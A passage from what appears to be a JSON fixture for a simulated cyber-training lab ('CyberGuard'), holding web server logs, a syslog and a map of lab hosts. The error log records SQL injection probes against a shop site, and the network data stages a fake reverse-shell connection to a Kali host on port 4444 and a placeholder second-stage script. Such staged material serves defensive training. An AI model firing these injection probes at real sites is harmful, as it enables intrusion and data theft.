HTTP/1.1\" 200 5246 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n198.51.100.23 - - [18/Nov/2026:09:49:12 +0530] \"GET /account/orders HTTP/1.1\" 200 5917 \"-\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n203.0.113.9 - - [18/Nov/2026:09:50:11 +0530] \"GET /products/1042 HTTP/1.1\" 200 3112 \"http://shop.lab/\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n100.64.12.7 - - [18/Nov/2026:09:52:04 +0530] \"GET /search?q=usb-c+hub HTTP/1.1\" 200 5068 \"http://shop.lab/\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n172.16.40.12 - - [18/Nov/2026:09:53:25 +0530] \"GET /static/js/app.js HTTP/1.1\" 200 8084 \"http://shop.lab/\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n100.64.3.90 - - [18/Nov/2026:09:56:11 +0530] \"GET /search?q=usb-c+hub HTTP/1.1\" 200 5016 \"-\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n203.0.113.9 - - [18/Nov/2026:09:58:18 +0530] \"GET /favicon.ico HTTP/1.1\" 200 3671 \"-\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n100.64.3.90 - - [18/Nov/2026:09:58:51 +0530] \"GET /favicon.ico HTTP/1.1\" 200 6481 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n192.0.2.144 - - [18/Nov/2026:10:01:23 +0530] \"GET /cart HTTP/1.1\" 200 1774 \"http://shop.lab/\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n203.0.113.9 - - [18/Nov/2026:10:03:54 +0530] \"GET /favicon.ico HTTP/1.1\" 200 7567 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n100.64.3.90 - - [18/Nov/2026:10:05:10 +0530] \"POST /cart/add HTTP/1.1\" 302 0 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n198.51.100.61 - - [18/Nov/2026:10:07:11 +0530] \"GET /products/2210 HTTP/1.1\" 200 6726 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n198.51.100.61 - - [18/Nov/2026:10:07:38 +0530] \"GET /products?category=laptops HTTP/1.1\" 200 5893 \"http://shop.lab/\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n100.64.3.90 - - [18/Nov/2026:10:09:11 +0530] \"GET /static/css/site.css HTTP/1.1\" 200 2673 \"http://shop.lab/\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n192.0.2.144 - - [18/Nov/2026:10:09:32 +0530] \"GET / HTTP/1.1\" 200 4593 \"-\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n192.0.2.18 - - [18/Nov/2026:10:12:12 +0530] \"GET /products?category=laptops HTTP/1.1\" 200 5120 \"http://shop.lab/\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n100.64.12.7 - - [18/Nov/2026:10:12:44 +0530] \"GET /search?q=wireless+mouse HTTP/1.1\" 200 7889 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n198.51.100.23 - - [18/Nov/2026:10:15:11 +0530] \"GET /account/orders HTTP/1.1\" 200 8843 \"-\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n192.0.2.18 - - [18/Nov/2026:10:16:45 +0530] \"GET / HTTP/1.1\" 200 6180 \"-\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n192.0.2.144 - - [18/Nov/2026:10:17:52 +0530] \"GET /login HTTP/1.1\" 200 6308 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n198.51.100.23 - - [18/Nov/2026:10:20:31 +0530] \"GET /search?q=wireless+mouse HTTP/1.1\" 200 8102 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n172.16.40.12 - - [18/Nov/2026:10:22:26 +0530] \"GET /static/css/site.css HTTP/1.1\" 200 666 \"-\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n100.64.12.7 - - [18/Nov/2026:10:24:14 +0530] \"GET /static/css/site.css HTTP/1.1\" 200 2098 \"http://shop.lab/\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n198.51.100.61 - - [18/Nov/2026:10:26:04 +0530] \"GET /favicon.ico HTTP/1.1\" 200 3268 \"-\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n203.0.113.9 - - [18/Nov/2026:10:28:26 +0530] \"GET /static/js/app.js HTTP/1.1\" 200 2609 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n198.51.100.23 - - [18/Nov/2026:10:30:43 +0530] \"GET /cart HTTP/1.1\" 200 3702 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n198.51.100.61 - - [18/Nov/2026:10:31:13 +0530] \"GET /cart HTTP/1.1\" 200 8844 \"-\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n100.64.3.90 - - [18/Nov/2026:10:33:52 +0530] \"GET /cart HTTP/1.1\" 200 999 \"http://shop.lab/\" \"Mozilla/5.0 (iPhone; CPU iPhone OS 18_1 like Mac OS X) AppleWebKit/605.1.15 Mobile/15E148\"\n198.51.100.23 - - [18/Nov/2026:10:37:52 +0530] \"GET /favicon.ico HTTP/1.1\" 200 5838 \"http://shop.lab/\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n192.0.2.18 - - [18/Nov/2026:10:39:46 +0530] \"GET /search?q=wireless+mouse HTTP/1.1\" 200 7604 \"http://shop.lab/\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n100.64.3.90 - - [18/Nov/2026:10:40:53 +0530] \"GET /static/css/site.css HTTP/1.1\" 200 8551 \"-\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n172.16.40.12 - - [18/Nov/2026:10:43:25 +0530] \"GET /static/js/app.js HTTP/1.1\" 200 1753 \"http://shop.lab/\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n203.0.113.9 - - [18/Nov/2026:10:46:19 +0530] \"GET /login HTTP/1.1\" 200 5213 \"http://shop.lab/\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n172.16.40.12 - - [18/Nov/2026:10:48:02 +0530] \"GET /cart HTTP/1.1\" 200 7705 \"http://shop.lab/\" \"Mozilla/5.0 (Macintosh; Intel Mac OS X 14_7) AppleWebKit/605.1.15 Version/18.1 Safari/605.1.15\"\n198.51.100.61 - - [18/Nov/2026:10:50:15 +0530] \"GET /search?q=usb-c+hub HTTP/1.1\" 200 1093 \"-\" \"Mozilla/5.0 (Linux; Android 15; Pixel 8) AppleWebKit/537.36 Chrome/131.0 Mobile Safari/537.36\"\n172.16.40.12 - - [18/Nov/2026:10:52:26 +0530] \"GET /account/orders HTTP/1.1\" 200 1339 \"-\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n198.51.100.61 - - [18/Nov/2026:10:54:29 +0530] \"GET /login HTTP/1.1\" 200 3021 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n100.64.3.90 - - [18/Nov/2026:10:57:24 +0530] \"GET / HTTP/1.1\" 200 2468 \"http://shop.lab/\" \"Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36\"\n"
+  },
+  "/var/log/shop/error.log": {
+   "type": "file",
+   "mode": "640",
+   "owner": "root",
+   "group": "adm",
+   "mtime": "2026-11-18T02:12:10",
+   "content": "2026/11/18 02:11:02 [error] 1182#1182: *5500 FastCGI sent in stderr: \"PHP Fatal error:  Uncaught mysqli_sql_exception: You have an error in your SQL syntax; check the manual that corresponds to your MySQL server version for the right syntax to use near '' at line 1 in /var/www/shop/products.php:27\" while reading response header from upstream, client: 185.220.101.47, server: shop.lab, request: \"GET /products?id=1042%27 HTTP/1.1\"\n2026/11/18 02:11:53 [error] 1182#1182: *5551 FastCGI sent in stderr: \"PHP Fatal error:  Uncaught mysqli_sql_exception: You have an error in your SQL syntax; check the manual that corresponds to your MySQL server version for the right syntax to use near '%'' at line 1 in /var/www/shop/search.php:27\" while reading response header from upstream, client: 185.220.101.47, server: shop.lab, request: \"GET /search?q=laptop%27 HTTP/1.1\"\n2026/11/18 02:12:08 [error] 1182#1182: *5566 FastCGI sent in stderr: \"PHP Fatal error:  Uncaught mysqli_sql_exception: Unknown column '6' in 'order clause' in /var/www/shop/search.php:27\" while reading response header from upstream, client: 185.220.101.47, server: shop.lab, request: \"GET /search?q=laptop%27%20ORDER%20BY%206--%20- HTTP/1.1\"\n"
+  },
+  "/var/log/syslog": {
+   "type": "file",
+   "mode": "640",
+   "owner": "syslog",
+   "group": "adm",
+   "mtime": "2026-11-22T00:17:01",
+   "content": "Nov 21 09:00:02 analyst-ws systemd[1]: Started cron.service - Regular background program processing daemon.\nNov 21 09:00:03 analyst-ws rsyslogd[601]: [origin software=\"rsyslogd\" swVersion=\"8.2312.0\"] start\nNov 21 09:00:04 analyst-ws systemd[1]: Started ssh.service - OpenBSD Secure Shell server.\nNov 21 12:17:01 analyst-ws CRON[2201]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)\nNov 21 18:42:10 analyst-ws systemd-logind[640]: New session 4 of user trainee.\nNov 21 21:46:58 analyst-ws systemd[1186]: Reloading requested from client PID 3290 ('systemctl') (unit session-4.scope)...\nNov 21 21:47:13 analyst-ws systemd[1186]: Started kworker-upd.service - Desktop update helper.\nNov 21 21:47:14 analyst-ws kworker-upd[3312]: connected\nNov 22 00:17:01 analyst-ws CRON[3501]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)\n"
+  }
+ },
+ "network": {
+  "subnet": "10.10.20.0/24",
+  "interface": {
+   "ip": "10.10.20.5",
+   "mac": "02:42:0a:0a:14:05",
+   "gateway": "10.10.20.1"
+  },
+  "dns_server": "10.10.20.53",
+  "self_ports": [
+   {
+    "port": 22,
+    "proto": "tcp",
+    "service": "ssh",
+    "version": "OpenSSH 9.6p1 Ubuntu 3ubuntu13.5"
+   }
+  ],
+  "hosts": [
+   {
+    "ip": "10.10.20.1",
+    "names": [
+     "gateway.lab"
+    ],
+    "latency_ms": 0.31,
+    "os": "Linux 5.15 (OpenWrt 23.05)",
+    "ports": [
+     {
+      "port": 53,
+      "proto": "tcp",
+      "service": "domain",
+      "version": "dnsmasq 2.90"
+     },
+     {
+      "port": 80,
+      "proto": "tcp",
+      "service": "http",
+      "version": "LuCI Lua http config"
+     }
+    ],
+    "http": {
+     "80": {
+      "server": "uhttpd",
+      "pages": {
+       "/": {
+        "body": "<html><body><h1>Router</h1><p>Please log in.</p></body></html>\n"
+       }
+      }
+     }
+    }
+   },
+   {
+    "ip": "10.10.20.10",
+    "names": [
+     "shop.lab",
+     "www.shop.lab"
+    ],
+    "latency_ms": 0.42,
+    "os": "Linux 6.8 (Ubuntu 24.04)",
+    "ports": [
+     {
+      "port": 22,
+      "proto": "tcp",
+      "service": "ssh",
+      "version": "OpenSSH 9.6p1 Ubuntu 3ubuntu13.5"
+     },
+     {
+      "port": 80,
+      "proto": "tcp",
+      "service": "http",
+      "version": "nginx 1.24.0 (Ubuntu)"
+     },
+     {
+      "port": 3306,
+      "proto": "tcp",
+      "service": "mysql",
+      "version": "MySQL 8.0.36-0ubuntu0.24.04.1"
+     }
+    ],
+    "http": {
+     "80": {
+      "server": "nginx/1.24.0 (Ubuntu)",
+      "headers": {
+       "X-Powered-By": "PHP/7.4.3"
+      },
+      "pages": {
+       "/": {
+        "body": "<!DOCTYPE html>\n<html lang=\"en\">\n<head><title>ShopKart - Laptops, accessories and more</title></head>\n<body>\n  <h1>ShopKart</h1>\n  <form action=\"/search\"><input name=\"q\" placeholder=\"Search products\"><button>Search</button></form>\n  <ul>\n    <li><a href=\"/products?category=laptops\">Laptops</a></li>\n    <li><a href=\"/products?category=accessories\">Accessories</a></li>\n    <li><a href=\"/login\">Staff login</a></li>\n  </ul>\n  <!-- TODO: remove /admin-backup/ before go-live (Arjun) -->\n</body>\n</html>\n",
+        "headers": {
+         "Set-Cookie": "PHPSESSID=8f3c2a91d0b4e7f6; path=/"
+        }
+       },
+       "/robots.txt": {
+        "type": "text/plain",
+        "body": "User-agent: *\nDisallow: /admin-backup/\nDisallow: /cart\n"
+       },
+       "/admin-backup/": {
+        "body": "<html>\n<head><title>Index of /admin-backup/</title></head>\n<body>\n<h1>Index of /admin-backup/</h1><hr><pre><a href=\"../\">../</a>\n<a href=\"shopkart-db-2026-11-01.sql\">shopkart-db-2026-11-01.sql</a>             01-Nov-2026 03:00    4085K\n<a href=\"old-admin-panel.zip\">old-admin-panel.zip</a>                    12-Sep-2026 17:21     912K\n</pre><hr></body>\n</html>\n"
+       },
+       "/admin-backup/shopkart-db-2026-11-01.sql": {
+        "type": "application/sql",
+        "body": "-- MySQL dump 10.13  Distrib 8.0.36, for Linux (x86_64)\n-- Host: localhost    Database: shopkart\n-- (CyberGuard training data: the hashes below are fake)\nCREATE TABLE `users` (\n  `id` int NOT NULL AUTO_INCREMENT,\n  `username` varchar(60) NOT NULL,\n  `password` varchar(255) NOT NULL,\n  `email` varchar(120) NOT NULL,\n  PRIMARY KEY (`id`)\n);\nINSERT INTO `users` VALUES (1,'admin','$2y$10$FAKEFAKEFAKEfakeHashForTrainingOnly0000000000000000000','admin@shop.lab');\n-- ... 41,812 more rows ...\n"
+       },
+       "/login": {
+        "body": "<!DOCTYPE html>\n<html><head><title>ShopKart staff login</title></head>\n<body><form method=\"post\" action=\"/login\"><input name=\"username\"><input name=\"password\" type=\"password\">\n<button>Log in</button></form></body></html>\n",
+        "methods": [
+         "GET",
+         "HEAD",
+         "POST"
+        ],
+        "post_body": "<p>Invalid username or password.</p>\n"
+       },
+       "/search": {
+        "body": "<html><body><h1>Search results</h1><p>3 products found.</p></body></html>\n"
+       },
+       "/admin": {
+        "status": 302,
+        "headers": {
+         "Location": "/login"
+        },
+        "body": ""
+       }
+      }
+     }
+    }
+   },
+   {
+    "ip": "10.10.20.11",
+    "names": [
+     "blog.lab"
+    ],
+    "latency_ms": 0.47,
+    "os": "Linux 5.4 (Ubuntu 20.04)",
+    "ports": [
+     {
+      "port": 80,
+      "proto": "tcp",
+      "service": "http",
+      "version": "Apache httpd 2.4.41 ((Ubuntu))"
+     }
+    ],
+    "http": {
+     "80": {
+      "server": "Apache/2.4.41 (Ubuntu)",
+      "pages": {
+       "/": {
+        "body": "<!DOCTYPE html>\n<html><head><title>Daily Byte - security tips for everyone</title></head>\n<body><h1>Daily Byte</h1>\n<article><h2>Five password tips</h2><p>Use a password manager. Turn on MFA. ...</p>\n<a href=\"/posts/five-password-tips#comments\">40 comments</a></article>\n</body></html>\n"
+       }
+      }
+     }
+    }
+   },
+   {
+    "ip": "10.10.20.12",
+    "names": [
+     "portal.lab"
+    ],
+    "latency_ms": 0.39,
+    "os": "Linux 5.4 (Ubuntu 20.04)",
+    "ports": [
+     {
+      "port": 22,
+      "proto": "tcp",
+      "service": "ssh",
+      "version": "OpenSSH 8.2p1 Ubuntu 4ubuntu0.11"
+     },
+     {
+      "port": 443,
+      "proto": "tcp",
+      "service": "https",
+      "version": "nginx 1.18.0 (Ubuntu)"
+     }
+    ],
+    "http": {
+     "443": {
+      "server": "nginx/1.18.0 (Ubuntu)",
+      "tls": "self-signed",
+      "pages": {
+       "/": {
+        "body": "<!DOCTYPE html>\n<html><head><title>ShopKart staff portal</title></head>\n<body><h1>Staff portal</h1><form method=\"post\" action=\"/login\"><input name=\"user\"><input name=\"pass\" type=\"password\">\n<button>Sign in</button></form><p>Internal use only.</p></body></html>\n"
+       }
+      }
+     }
+    }
+   },
+   {
+    "ip": "10.10.20.53",
+    "names": [
+     "dns.lab"
+    ],
+    "latency_ms": 0.35,
+    "os": "Linux 6.8 (Ubuntu 24.04)",
+    "ports": [
+     {
+      "port": 53,
+      "proto": "tcp",
+      "service": "domain",
+      "version": "ISC BIND 9.18.28"
+     }
+    ]
+   },
+   {
+    "ip": "10.10.20.66",
+    "names": [],
+    "latency_ms": 0.88,
+    "os": "Linux 6.1 (Kali)",
+    "ports": [
+     {
+      "port": 4444,
+      "proto": "tcp",
+      "service": "krb524",
+      "version": ""
+     },
+     {
+      "port": 8080,
+      "proto": "tcp",
+      "service": "http",
+      "version": "SimpleHTTPServer 0.6 (Python 3.12.3)"
+     }
+    ],
+    "http": {
+     "8080": {
+      "server": "SimpleHTTP/0.6 Python/3.12.3",
+      "pages": {
+       "/": {
+        "body": "<html><body><h1>Directory listing for /</h1><ul><li>k</li><li>stage2.ps1</li></ul></body></html>\n"
+       },
+       "/stage2.ps1": {
+        "type": "text/plain",
+        "body": "# CyberGuard training sample: harmless placeholder for an attacker's second-stage script.\n"
+       }
+      }
+     }
+    }
+   }
+  ],
+  "dns_extra": {
+   "shop.lab": {
+    "MX": [
+     "10 mail.shop.lab."
+    ],
+    "TXT": [
+     "\"v=spf1 ip4:10.10.20.10 -all\""
+    ]
+   }
+  },
+  "sockets": [
+   {
+    "proto": "tcp",
+    "local": "0.0.0.0:22",
+    "remote": "0.0.0.0:*",
+    "state": "LISTEN",
+    "owner": "root",
+    "program": "812/sshd"
+   },
+   {
+    "proto": "tcp",
+    "local": "127.0.0.53:53",
+    "remote": "0.0.0.0:*",
+    "state": "LISTEN",
+    "owner": "systemd-resolve",
+    "program": "598/systemd-resolve"
+   },
+   {
+    "proto": "tcp",
+    "local": "127.0.0.1:631",
+    "remote": "0.0.0.0:*",
+    "state": "LISTEN",
+    "owner": "root",
+    "program": "702/cupsd"
+   },
+   {
+    "proto": "tcp",
+    "local": "10.10.20.5:41922",
+    "remote": "10.10.20.66:4444",
+    "state": "ESTABLISHED",
+    "owner": "trainee",
+    "program": "3312/kworker-upd"
+   },
+   {
+    "proto": "tcp",
+    "local": "10.10.20.5:51022",
+    "remote": "10.10.20.10:80",
+    "state": "TIME_WAIT",
+    "owner": "trainee",
+    "program": "-"
+   },
+   {
+    "proto": "udp",
+    "local": "127.0.0.53:53",
+    "remote": "0.0.0.0:*",
+    "state": "",
+    "owner": "systemd-resolve",
+    "program": "598/systemd-resolve"
+   }
+  ]
+ }
+}
